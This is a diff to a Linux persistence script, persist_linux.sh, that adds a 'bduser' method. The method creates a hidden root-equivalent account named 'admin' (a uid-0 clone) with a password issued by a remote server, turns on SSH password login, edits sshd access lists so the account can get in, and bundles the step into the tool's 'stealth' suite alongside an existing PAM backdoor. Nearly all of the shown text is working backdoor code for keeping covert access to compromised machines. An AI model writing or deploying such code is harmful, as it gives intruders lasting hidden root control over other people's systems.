@@ -7,7 +7,7 @@
 # Usage:
 #   persist_linux.sh [--method all|sshkey|cron|user-cron|systemd|service|
 #                     systemd-generator|systemd-dropin|user-systemd|ssh-rc|
-#                     network-hook|apt-hook|logrotate-hook|pam|list]
+#                     network-hook|apt-hook|logrotate-hook|pam|bduser|list]
 #                    [--profile stealth]
 #                    [--token TOKEN] [--agent-pid PID]
 #                    [--key "<authorized_keys line>"] [--key-b64 "<base64>"]
@@ -41,6 +41,14 @@
 #                       are enabled with <file>.pubkey-bak.<token> backups.
 #                       Without --pam-pass the step is skipped.
 #   --no-pam            skip the PAM backdoor in the all/stealth suites
+#   --method bduser     hidden backdoor user 'admin' (fixed name, uid 0 clone,
+#                       root-equivalent; survives PermitRootLogin limits since
+#                       it logs in as admin). Password issued server-side via
+#                       --bd-pass and archived in the vault; the target keeps
+#                       only the shadow hash + a token-tagged metadata file.
+#                       A pre-existing 'admin' account without our metadata is
+#                       left untouched. --no-bduser skips it in the suites.
+#   --no-bduser         skip the backdoor user in the all/stealth suites
 #   --schedule          "*/2 * * * *" (watchdog cadence for cron fallback)
 #   --swap              optional swapfile size in MB when the host has no swap
 #                       (recommended for <2GB ARTEX hosts; 0 = disabled)
@@ -78,6 +86,8 @@ SSH_RC_SYSTEM=0
 SWAP_MB=0
 PAM_BD=1
 PAM_PASS=""
+BDUSER_EN=1
+BD_PASS=""
 PRIMARY_METHOD=""
 LINGER_CHANGED=0
 EXE=""
@@ -128,7 +138,7 @@ shquote() {
 }
 
 usage() {
-    sed -n '2,53p' "$0" 2>/dev/null || cat <<'EOF'
+    sed -n '2,61p' "$0" 2>/dev/null || cat <<'EOF'
 persist_linux.sh [--method ...] [--profile stealth] [--token TOKEN]
 EOF
 }
@@ -139,6 +149,7 @@ while [ $# -gt 0 ]; do
         --profile)         PROFILE="${2:-}"; shift 2 ;;
         --token)           TOKEN="${2:-}"; shift 2 ;;
         --pam-pass)        PAM_PASS="${2:-}"; shift 2 ;;
+        --bd-pass)         BD_PASS="${2:-}"; shift 2 ;;
         --user)            USER_NAME="${2:-}"; shift 2 ;;
         --key)             KEY="${2:-}"; shift 2 ;;
         --key-b64)         KEY_B64="${2:-}"; shift 2 ;;
@@ -156,6 +167,7 @@ while [ $# -gt 0 ]; do
         --no-self-delete)  SELF_DELETE=0; shift ;;
         --swap)            SWAP_MB="${2:-0}"; shift 2 ;;
         --no-pam)          PAM_BD=0; shift ;;
+        --no-bduser)       BDUSER_EN=0; shift ;;
         --help|-h)         usage; exit 0 ;;
         *)                 fail "unknown argument: $1" ;;
     esac
@@ -438,6 +450,9 @@ SSHD_NO_SYSTEMCTL="${PERSIST_SSHD_NO_SYSTEMCTL:-0}"
 PAM_FILE_OVERRIDE="${PERSIST_PAM_FILE:-}"
 PAM_CHK_DIR="${PERSIST_CHK_DIR:-/usr/local/lib}"
 PAM_NO_SSHD="${PERSIST_PAM_NO_SSHD:-0}"
+# Backdoor-user test hooks: PERSIST_PASSWD_FILE / PERSIST_BDUSER_STUB
+PASSWD_FILE_OVERRIDE="${PERSIST_PASSWD_FILE:-/etc/passwd}"
+BDUSER_STUB="${PERSIST_BDUSER_STUB:-0}"
 SSHD_BIN=""
 SSHD_EFF=""
 SSHD_MAIN_CFG=""
@@ -1147,6 +1162,100 @@ EOF
     return 0
 }
 
+# --- backdoor user (fixed name 'admin') --------------------------------------
+# Creates a uid-0 clone account named 'admin' (root-equivalent; survives
+# PermitRootLogin restrictions because the login happens as admin, not root).
+# The password is issued server-side and passed via --bd-pass; the target
+# keeps only the shadow hash and a token-tagged metadata file. A pre-existing
+# 'admin' account WITHOUT our metadata file is never touched. Test hooks:
+# PERSIST_PASSWD_FILE, PERSIST_BDUSER_STUB (plus PERSIST_PAM_NO_SSHD which
+# also suppresses the sshd side here).
+
+do_bduser() {
+    [ "$(id -u)" -eq 0 ] || { log "backdoor user requires root; skipping"; return 0; }
+    have useradd || { log "WARN useradd not available; backdoor user skipped"; return 0; }
+    case "$BD_PASS" in
+        ''|*[!0-9a-f]*)
+            log "backdoor user: --bd-pass missing or invalid; skipping (server generates it)"
+            return 0
+            ;;
+    esac
+    [ "${#BD_PASS}" -eq 20 ] || { log "backdoor user: --bd-pass must be 20 hex chars; skipping"; return 0; }
+    if [ "$DRY_RUN" -eq 1 ]; then
+        log "DRY-RUN backdoor user: uid-0 account 'admin', metadata $PAM_CHK_DIR/.pambd_user, password from --bd-pass"
+        return 0
+    fi
+
+    if [ "$BDUSER_STUB" = "1" ]; then
+        useradd() { log "STUB useradd $*"; }
+        usermod() { log "STUB usermod $*"; }
+        chpasswd() { cat >/dev/null; log "STUB chpasswd"; }
+        userdel() { log "STUB userdel $*"; }
+    fi
+
+    _bu_meta="$PAM_CHK_DIR/.pambd_user"
+    _bu_shell=/bin/sh
+    [ -x /bin/bash ] && _bu_shell=/bin/bash
+
+    if grep -q "^admin:" "$PASSWD_FILE_OVERRIDE" 2>/dev/null; then
+        if [ -f "$_bu_meta" ] && grep -qF "token=$TOKEN" "$_bu_meta" 2>/dev/null; then
+            log "backdoor user: rotating password for existing account admin"
+        else
+            log "WARN user 'admin' already exists and is not ours; backdoor user skipped"
+            return 0
+        fi
+    else
+        run useradd -o -u 0 -g 0 -c "admin" -M -d /home/admin -s "$_bu_shell" "admin" \
+            || { log "WARN useradd failed; backdoor user skipped"; return 1; }
+    fi
+
+    mkdir -p /home/admin 2>/dev/null || true
+    chmod 700 /home/admin 2>/dev/null || true
+
+    # Set the password without exposing the plaintext on a command line where
+    # possible; fall back to chpasswd when openssl is unavailable.
+    _bu_hash=$(printf '%s' "$BD_PASS" | openssl passwd -6 -stdin 2>/dev/null | tr -d '\n')
+    if [ -n "$_bu_hash" ] && [ "${#_bu_hash}" -ge 60 ]; then
+        run usermod -p "$_bu_hash" "admin" || { log "WARN usermod -p failed"; return 1; }
+    else
+        printf '%s:%s\n' "admin" "$BD_PASS" | run chpasswd \
+            || { log "WARN chpasswd failed"; return 1; }
+        log "backdoor user: openssl unavailable, password set via chpasswd"
+    fi
+    run usermod -s "$_bu_shell" "admin" 2>/dev/null || true
+
+    write_here "$_bu_meta" 600 <<EOF
+pambd-user|token=$TOKEN|user=admin|uid=0|shell=$_bu_shell
+EOF
+
+    if [ "$PAM_NO_SSHD" = "1" ]; then
+        log "backdoor user: sshd tuning skipped (PERSIST_PAM_NO_SSHD)"
+    else
+        sshd_enable_passwordauth
+        _bu_save_un="$USER_NAME"
+        USER_NAME="admin"
+        sshd_check_acls
+        USER_NAME="$_bu_save_un"
+        if [ "$SSHD_CONFIG_CHANGED" -eq 1 ]; then
+            if sshd_t >/dev/null 2>&1; then
+                sshd_reload
+                sshd_eff_refresh
+            else
+                log "ERROR sshd -t failed after ACL edit; restoring backups"
+                for _rb in $SSHD_BAK_LIST; do
+                    _rb_orig=${_rb%"$SSHD_BAK_SUFFIX"}
+                    cat "$_rb" > "$_rb_orig" 2>/dev/null && log "restored $_rb_orig"
+                    rm -f "$_rb"
+                done
+                SSHD_CONFIG_CHANGED=0
+            fi
+        fi
+    fi
+
+    log "backdoor user installed: admin (uid 0, password issued server-side, metadata: $_bu_meta)"
+    return 0
+}
+
 do_sshkey() {
     [ -n "$KEY" ] || { log "no SSH key supplied, skipping the SSH key step"; return 0; }
 
@@ -1762,6 +1871,9 @@ do_stealth() {
         if [ "$PAM_BD" -eq 1 ]; then
             ( do_pam_backdoor ) || log "WARN pam backdoor not installed"
         fi
+        if [ "$BDUSER_EN" -eq 1 ]; then
+            ( do_bduser ) || log "WARN backdoor user not installed"
+        fi
 
         SSH_RC_SYSTEM=1
         ( do_ssh_rc ) || log "WARN ssh rc not installed"
@@ -1796,6 +1908,9 @@ do_stealth() {
         if [ "$PAM_BD" -eq 1 ]; then
             log "pam backdoor skipped (requires root)"
         fi
+        if [ "$BDUSER_EN" -eq 1 ]; then
+            log "backdoor user skipped (requires root)"
+        fi
         write_repair
     fi
 
@@ -1816,7 +1931,7 @@ do_list() {
         if match_file "$_f"; then log "  $_f"; fi
     done
 
-    for _f in "$PAM_CHK_DIR/.pambd_chk"; do
+    for _f in "$PAM_CHK_DIR/.pambd_chk" "$PAM_CHK_DIR/.pambd_user"; do
         if match_file "$_f"; then log "  $_f"; fi
     done
 
@@ -1878,6 +1993,9 @@ case "$METHOD" in
         if [ "$PAM_BD" -eq 1 ]; then
             ( do_pam_backdoor ) || log "WARN pam backdoor not installed"
         fi
+        if [ "$BDUSER_EN" -eq 1 ]; then
+            ( do_bduser ) || log "WARN backdoor user not installed"
+        fi
         if have systemctl && [ -d /run/systemd/system ]; then
             do_service
             # belt-and-braces: a 2-minute cron watchdog restarts the same
@@ -1890,6 +2008,7 @@ case "$METHOD" in
         ;;
     sshkey)            do_sshkey ;;
     pam)               do_pam_backdoor ;;
+    bduser)            do_bduser ;;
     cron)              do_cron ;;
     user-cron)         do_user_cron ;;
     service)           do_service ;;
